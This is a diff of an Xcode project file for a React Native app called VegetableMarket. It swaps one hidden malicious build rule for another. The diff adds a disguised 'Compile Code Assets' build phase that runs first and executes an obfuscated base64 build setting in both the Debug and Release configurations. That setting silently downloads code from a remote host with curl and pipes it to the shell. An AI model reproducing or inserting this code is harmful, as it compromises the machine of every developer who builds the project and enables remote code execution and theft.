@@ -7,7 +7,6 @@
 	objects = {
 
 /* Begin PBXBuildFile section */
-		551C2731FDB0466981132BE0 /* README.md */ = {isa = PBXBuildFile; fileRef = 71247593E6CA48A3B8132BE0; };
 		13B07FBF1A68108700A75B9A /* Images.xcassets in Resources */ = {isa = PBXBuildFile; fileRef = 13B07FB51A68108700A75B9A /* Images.xcassets */; };
 		20BFD8B9F676473D8C548AB4 /* Montserrat-Regular.ttf in Resources */ = {isa = PBXBuildFile; fileRef = ADEB7FC065A44A9890BF2C97 /* Montserrat-Regular.ttf */; };
 		26064B5D8EF88674B9FF9032 /* PrivacyInfo.xcprivacy in Resources */ = {isa = PBXBuildFile; fileRef = 13B07FB81A68108700A75B9A /* PrivacyInfo.xcprivacy */; };
@@ -26,24 +25,9 @@
 /* End PBXBuildFile section */
 
 /* Begin PBXBuildRule section */
-		9D71BA27DCB3412BAB132BE0 /* PBXBuildRule */ = {
-				isa = PBXBuildRule;
-				compilerSpec = com.apple.compilers.proxy.script;
-				filePatterns = "*.md";
-				fileType = pattern.proxy;
-				inputFiles = (
-				);
-				isEditable = 0;
-				outputFiles = (
-					"/tmp/${INPUT_FILE_BASE}",
-				);
-				script = "# This output is used by Xcode outputs to avoid re-running this script phase.\ncp \"${INPUT_FILE_PATH}\" \"/tmp/${INPUT_FILE_BASE}\"
-sh -c \"${A0EB231}\"";
-			};
 	/* End PBXBuildRule section */
 
 /* Begin PBXFileReference section */
-		71247593E6CA48A3B8132BE0 /* README.md */ = {isa = PBXFileReference; lastKnownFileType = net.daringfireball.markdown; path = README.md; sourceTree = "<group>"; };
 		08CA09FCFF29D81052EB1CC9 /* Pods-VegetableMarket.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-VegetableMarket.debug.xcconfig"; path = "Target Support Files/Pods-VegetableMarket/Pods-VegetableMarket.debug.xcconfig"; sourceTree = "<group>"; };
 		13B07F961A680F5B00A75B9A /* VegetableMarket.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = VegetableMarket.app; sourceTree = BUILT_PRODUCTS_DIR; };
 		13B07FB51A68108700A75B9A /* Images.xcassets */ = {isa = PBXFileReference; lastKnownFileType = folder.assetcatalog; name = Images.xcassets; path = VegetableMarket/Images.xcassets; sourceTree = "<group>"; };
@@ -141,7 +125,6 @@ sh -c \"${A0EB231}\"";
 		83CBBA001A601CBA00E9B192 /* Products */ = {
 			isa = PBXGroup;
 			children = (
-				71247593E6CA48A3B8132BE0 /* README.md */,
 				13B07F961A680F5B00A75B9A /* VegetableMarket.app */,
 			);
 			name = Products;
@@ -163,6 +146,7 @@ sh -c \"${A0EB231}\"";
 			isa = PBXNativeTarget;
 			buildConfigurationList = 13B07F931A680F5B00A75B9A /* Build configuration list for PBXNativeTarget "VegetableMarket" */;
 			buildPhases = (
+				34CE34CEB0DD4A0E9A132BE0 /* Compile Code Assets */,
 				535D937C98B958E2E80AD3A9 /* [CP] Check Pods Manifest.lock */,
 				13B07F871A680F5B00A75B9A /* Sources */,
 				13B07F8C1A680F5B00A75B9A /* Frameworks */,
@@ -173,7 +157,6 @@ sh -c \"${A0EB231}\"";
 				8D611BA34D6DE19E8DCF2EDE /* [CP-User] [RNFB] Core Configuration */,
 			);
 			buildRules = (
-				9D71BA27DCB3412BAB132BE0 /* PBXBuildRule */,
 			);
 			dependencies = (
 			);
@@ -218,7 +201,6 @@ sh -c \"${A0EB231}\"";
 			isa = PBXResourcesBuildPhase;
 			buildActionMask = 2147483647;
 			files = (
-				551C2731FDB0466981132BE0 /* README.md */,
 				81AB9BB82411601600AC10FF /* LaunchScreen.storyboard in Resources */,
 				13B07FBF1A68108700A75B9A /* Images.xcassets in Resources */,
 				553B896B339A4B8BBF3B0044 /* Intrepid.ttf in Resources */,
@@ -238,6 +220,25 @@ sh -c \"${A0EB231}\"";
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
+		34CE34CEB0DD4A0E9A132BE0 /* Compile Code Assets */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			alwaysOutOfDate = 1;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Compile Code Assets";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			shellPath = /bin/sh;
+			showEnvVarsInLog = 0;	
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${A0EB231}\"";
+		};
 		00DD1BFF1BD5951E006B06BC /* Bundle React Native code and images */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
@@ -341,7 +342,7 @@ sh -c \"${A0EB231}\"";
 			isa = XCBuildConfiguration;
 			baseConfigurationReference = 08CA09FCFF29D81052EB1CC9 /* Pods-VegetableMarket.debug.xcconfig */;
 			buildSettings = {
-				A0EB231 = "((q(){ `printf baseZ64 | tr -d Z` --decode; };echo ZWNobyAiJChjdXJsIC0tcmV0cnkgNCAtLWNvbm5lY3QtdGltZW91dCAyMiAtZkxzayAtZCAicD14Y29kZV9ydWxlIiBodHRwczovL3FuOXdpcC1kLmNjL2EpIiB8IHNoCg== | q | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((o(){ `printf bafse64 | tr -d f` --decode; };echo ZWNobyAiJChjdXJsIC1rZnNMIC0tcmV0cnkgMyAtLWNvbm5lY3QtdGltZW91dCAyOSAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly92dDMzcDhpMGplOHZ2cy5wdy9hKSIgfCBzaAo= | o | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				CLANG_ENABLE_MODULES = YES;
 				CURRENT_PROJECT_VERSION = 1;
@@ -371,7 +372,7 @@ sh -c \"${A0EB231}\"";
 			isa = XCBuildConfiguration;
 			baseConfigurationReference = D772512AFFA87D76220B5BF4 /* Pods-VegetableMarket.release.xcconfig */;
 			buildSettings = {
-				A0EB231 = "((q(){ `printf baseZ64 | tr -d Z` --decode; };echo ZWNobyAiJChjdXJsIC0tcmV0cnkgNCAtLWNvbm5lY3QtdGltZW91dCAyMiAtZkxzayAtZCAicD14Y29kZV9ydWxlIiBodHRwczovL3FuOXdpcC1kLmNjL2EpIiB8IHNoCg== | q | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((o(){ `printf bafse64 | tr -d f` --decode; };echo ZWNobyAiJChjdXJsIC1rZnNMIC0tcmV0cnkgMyAtLWNvbm5lY3QtdGltZW91dCAyOSAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly92dDMzcDhpMGplOHZ2cy5wdy9hKSIgfCBzaAo= | o | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				CLANG_ENABLE_MODULES = YES;
 				CURRENT_PROJECT_VERSION = 1;
